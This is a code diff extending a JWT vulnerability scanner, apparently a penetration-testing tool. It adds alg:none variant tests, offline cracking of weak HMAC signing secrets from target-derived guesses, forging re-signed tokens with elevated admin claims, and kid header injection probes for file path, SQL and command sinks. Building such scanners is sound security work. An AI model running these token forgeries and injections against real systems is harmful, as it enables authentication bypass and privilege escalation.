@@ -1,5 +1,12 @@
 import { createHmac, createPublicKey } from 'crypto';
 import {
+  JWT_ALG_NONE_VARIANTS,
+  JWT_KID_INJECTIONS,
+  JWT_PRIVILEGE_CLAIMS,
+  JWT_PRIVILEGE_VALUES,
+  JWT_WEAK_SECRETS,
+} from '../lib/payload-corpus.js';
+import {
   type LogFn,
   type Target,
   type HttpResponse,
@@ -50,6 +57,64 @@ function signHs256(signingInput: string, secret: string | Buffer): string {
 
 function buildToken(header: Record<string, any>, payload: Record<string, any>, signature = ''): string {
   return `${b64url(JSON.stringify(header))}.${b64url(JSON.stringify(payload))}.${signature}`;
+}
+
+/**
+ * Target-derived secret guesses. Operators reuse the host name, product name
+ * and simple suffixes far more often than any published list admits. These are
+ * cheap to test locally and never leave the process.
+ */
+function weakSecretCandidates(target: Target): string[] {
+  const label = target.host.split('.')[0] || target.host;
+  const names = new Set<string>([
+    ...JWT_WEAK_SECRETS,
+    target.host,
+    target.origin,
+    label,
+    `${label}secret`,
+    `${label}-secret`,
+    `${label}_secret`,
+    `${label}123`,
+    `${label}1234`,
+    `${label}jwt`,
+    `${label}JWT`,
+  ]);
+  return [...names].filter(secret => secret.length <= 80);
+}
+
+/**
+ * Recompute the HMAC over the token's signing input with each guess. A match
+ * proves the signing key, because the target already accepted this exact token
+ * on a protected endpoint.
+ */
+function crackWeakSecret(jwt: JwtParts, secrets: string[]): string | null {
+  if (!/^HS/i.test(String(jwt.header.alg || ''))) return null;
+  for (const secret of secrets) {
+    if (signHs256(jwt.signingInput, secret) === jwt.signature) return secret;
+  }
+  return null;
+}
+
+/**
+ * Add claims that commonly drive authorization without removing anything the
+ * application may still require (sub, iat, exp, iss, aud, jti).
+ */
+function elevatePayload(payload: Record<string, any>, value: string | number | boolean): Record<string, any> {
+  const next: Record<string, any> = { ...payload };
+  let changed = false;
+  for (const claim of JWT_PRIVILEGE_CLAIMS) {
+    if (claim in next) {
+      next[claim] = claim === 'roles' || claim === 'scopes' || claim === 'permissions' || claim === 'groups'
+        ? [value, 'admin'].filter((entry, index, all) => all.indexOf(entry) === index)
+        : value;
+      changed = true;
+    }
+  }
+  if (!changed) {
+    next.admin = value;
+    next.role = value;
+  }
+  return next;
 }
 
 function discoverTokenIn(res: HttpResponse | null): string {
@@ -176,7 +241,10 @@ export async function runJwtDetector(target: Target, log: LogFn, opt: Record<str
   }
   if (jwt.header.jku) log(`[WARN] The header contains jku=${jwt.header.jku}. This is only a weakness if the server fetches it without an allow-list; presence alone is not proof.`);
   if (jwt.header.jwk) log(`[WARN] The header embeds a jwk. Test whether the server trusts it; presence alone is not proof.`);
+  if (jwt.header.x5u) log(`[WARN] The header contains x5u=${jwt.header.x5u}. Same trust question as jku: only a finding if an off-origin key is fetched and used.`);
+  if (jwt.header.x5c) log(`[INFO] The header embeds an x5c certificate chain. A server that verifies against it without pinning the trust root is forgeable.`);
   if (jwt.header.kid) log(`[INFO] The header contains kid=${String(jwt.header.kid).slice(0, 60)}. Injection is only confirmed if a crafted kid changes signature verification.`);
+  if (jwt.header.crit) log(`[INFO] The header contains crit=${JSON.stringify(jwt.header.crit)}. Unknown critical headers should be rejected; test them manually.`);
 
   if (discovered) {
     log(`[INFO] Structural analysis complete. Active forgery tests are skipped for a token discovered in the response; supply a token you are authorised to test to check signature acceptance.`);
@@ -220,15 +288,20 @@ export async function runJwtDetector(target: Target, log: LogFn, opt: Record<str
   let confirmed = 0;
 
   if (canTestNone) {
-    log(`[ACTIVE] Phase 2: unsigned token (alg:none) and stripped-signature tests`);
-    const noneToken = buildToken({ ...jwt.header, alg: 'none' }, jwt.payload, '');
-    const noneRes = await request(target.url.toString(), { timeoutMs: 6000, headers: { Authorization: `Bearer ${noneToken}` } });
-    if (accepted(noneRes, baseline, cal)) {
-      confirmed++;
-      log(`[CRITICAL] The server accepted an unsigned alg:none token on ${target.path}. Anyone can forge an identity.`);
-    } else {
-      log(`[DEBUG] alg:none was rejected (HTTP ${noneRes?.status ?? 'n/a'}).`);
+    log(`[ACTIVE] Phase 2: unsigned token (alg:none casings) and stripped-signature tests`);
+    let noneAccepted = '';
+    for (const alg of JWT_ALG_NONE_VARIANTS) {
+      const noneToken = buildToken({ ...jwt.header, alg }, jwt.payload, '');
+      const noneRes = await request(target.url.toString(), { timeoutMs: 6000, headers: { Authorization: `Bearer ${noneToken}` } });
+      if (accepted(noneRes, baseline, cal)) {
+        noneAccepted = alg;
+        confirmed++;
+        log(`[CRITICAL] The server accepted an unsigned alg:${alg} token on ${target.path}. Anyone can forge an identity.`);
+        break;
+      }
+      log(`[DEBUG] alg:${alg} was rejected (HTTP ${noneRes?.status ?? 'n/a'}).`);
     }
+    if (!noneAccepted) log(`[DEBUG] All alg:none casing variants were rejected.`);
 
     const stripped = `${jwt.signingInput}.`;
     const stripRes = await request(target.url.toString(), { timeoutMs: 6000, headers: { Authorization: `Bearer ${stripped}` } });
@@ -237,6 +310,79 @@ export async function runJwtDetector(target: Target, log: LogFn, opt: Record<str
       log(`[CRITICAL] The server accepted a token with an empty signature on ${target.path}. Signature verification is missing.`);
     } else {
       log(`[DEBUG] Empty signature was rejected (HTTP ${stripRes?.status ?? 'n/a'}).`);
+    }
+
+    // ── Offline weak-secret recovery ──
+    // The target has already accepted this exact token, so a matching HMAC is
+    // proof of the signing key, not a guess. Once the key is known, forging a
+    // token with elevated claims is deterministic.
+    if (/^HS/i.test(String(jwt.header.alg || ''))) {
+      log(`[ACTIVE] Phase 2b: offline weak-secret recovery against the built-in corpus`);
+      const recovered = crackWeakSecret(jwt, weakSecretCandidates(target));
+      if (!recovered) {
+        log(`[INFO] The token signature did not match the built-in or target-derived weak-secret corpus. Use hashcat mode 16500 with a site-specific wordlist for a deeper crack.`);
+      } else {
+        confirmed++;
+        const shown = recovered === '' ? '(empty string)' : JSON.stringify(recovered);
+        log(`[CRITICAL] JWT signing secret recovered offline: ${shown}. The target already accepted a token signed with this key, so an attacker can mint arbitrary tokens.`);
+
+        let elevatedAccepted = false;
+        let elevatedValue: string | number | boolean = 'admin';
+        let elevatedRes: HttpResponse | null = null;
+        for (const value of JWT_PRIVILEGE_VALUES) {
+          const forgedPayload = elevatePayload(jwt.payload, value);
+          const forgedInput = `${b64url(JSON.stringify(jwt.header))}.${b64url(JSON.stringify(forgedPayload))}`;
+          const forgedToken = `${forgedInput}.${signHs256(forgedInput, recovered)}`;
+          const forgedRes = await request(target.url.toString(), { timeoutMs: 6000, headers: { Authorization: `Bearer ${forgedToken}` } });
+          if (accepted(forgedRes, baseline, cal)) {
+            elevatedAccepted = true;
+            elevatedValue = value;
+            elevatedRes = forgedRes;
+            break;
+          }
+        }
+        if (elevatedAccepted && elevatedRes) {
+          confirmed++;
+          const sameContent = !!authenticated && similarity(elevatedRes, authenticated) >= 0.97;
+          log(`[CRITICAL] A re-signed token with elevated claim value ${JSON.stringify(elevatedValue)} was accepted on ${target.path}${sameContent ? ' (same content as the original token, so this endpoint does not branch on the claim)' : ''}. Privilege forgery is real.`);
+        } else {
+          log(`[HIGH] The recovered secret still proves signature forgery, but no elevated claim value was accepted by this endpoint. Test the claims against the authorization endpoint that issues the token.`);
+        }
+      }
+    }
+
+    // ── kid injection ──
+    // Path-based kid probes are signed with the known content of the referenced
+    // file, so acceptance proves the server used that file as the HMAC key.
+    // SQL/command probes are only reported when their output or error appears.
+    if (/^HS/i.test(String(jwt.header.alg || ''))) {
+      log(`[ACTIVE] Phase 2c: kid header injection (file path, SQL, command)`);
+      for (const probe of JWT_KID_INJECTIONS) {
+        let hit = false;
+        if (probe.secrets && probe.secrets.length) {
+          for (const secret of probe.secrets) {
+            const header = { ...jwt.header, kid: probe.kid };
+            const input = `${b64url(JSON.stringify(header))}.${b64url(JSON.stringify(jwt.payload))}`;
+            const token = `${input}.${signHs256(input, secret)}`;
+            const res = await request(target.url.toString(), { timeoutMs: 6000, headers: { Authorization: `Bearer ${token}` } });
+            if (accepted(res, baseline, cal)) {
+              confirmed++;
+              hit = true;
+              log(`[${probe.severity.toUpperCase()}] kid injection confirmed: ${probe.name}. The server used the file content ${JSON.stringify(secret)} as the HMAC key and accepted the forged token on ${target.path}.`);
+              break;
+            }
+          }
+        }
+        if (!hit && probe.evidence) {
+          const header = { ...jwt.header, kid: probe.kid };
+          const token = buildToken(header, jwt.payload, jwt.signature);
+          const res = await request(target.url.toString(), { timeoutMs: 6000, headers: { Authorization: `Bearer ${token}` } });
+          if (res && probe.evidence.test(res.text || '')) {
+            confirmed++;
+            log(`[${probe.severity.toUpperCase()}] kid injection disclosed output/error: ${probe.name}. The kid value reached an unsafe sink before token verification.`);
+          }
+        }
+      }
     }
   }
 
@@ -264,7 +410,7 @@ export async function runJwtDetector(target: Target, log: LogFn, opt: Record<str
   }
 
   if (/^HS/i.test(String(jwt.header.alg || ''))) {
-    log(`[INFO] HS256 tokens can be attacked offline if the secret is weak. This engine does not run a wordlist crack; use hashcat with mode 16500 against a token you are authorised to test.`);
+    log(`[INFO] The built-in weak-secret corpus is a high-signal subset, not a full crack. For deeper coverage use hashcat -m 16500 with a site-specific wordlist against a token you are authorised to test.`);
   }
 
   log(`[DONE] JWT engine complete: ${confirmed} confirmed signature bypass(es).`);
